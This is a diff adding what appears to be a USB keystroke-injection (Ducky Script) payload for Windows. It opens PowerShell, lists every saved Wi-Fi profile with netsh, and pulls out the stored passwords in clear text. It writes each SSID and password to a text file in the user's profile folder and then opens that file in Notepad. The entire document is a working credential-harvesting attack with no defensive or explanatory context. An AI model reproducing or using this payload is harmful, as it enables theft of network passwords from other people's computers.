@@ -1,0 +1,34 @@
+GUI r
+DELAY 300
+STRING powershell
+ENTER
+DELAY 1000
+
+STRING $p=netsh wlan show profiles | ForEach-Object { if ($_ -match 'All User Profile\s*:\s*(.*)') { $matches[1].Trim() } }
+ENTER
+DELAY 800
+
+STRING foreach ($n in $p) {
+ENTER
+STRING $d=netsh wlan show profile name="$n" key=clear;
+ENTER
+STRING $l=$d | Where-Object { $_ -match 'Key Content\s*:\s*(.*)' };
+ENTER
+STRING if ($l) {
+ENTER
+STRING $k=($l -split ':')[1].Trim();
+ENTER
+STRING "SSID: $n | PASS: $k" | Out-File -Append "$env:USERPROFILE\\wifi_passwords.txt"
+ENTER
+STRING } else {
+ENTER
+STRING "SSID: $n | PASS: [NO PASSWORD]" | Out-File -Append "$env:USERPROFILE\\wifi_passwords.txt"
+ENTER
+STRING }
+ENTER
+STRING }
+ENTER
+DELAY 800
+
+STRING notepad "$env:USERPROFILE\\wifi_passwords.txt"
+ENTER
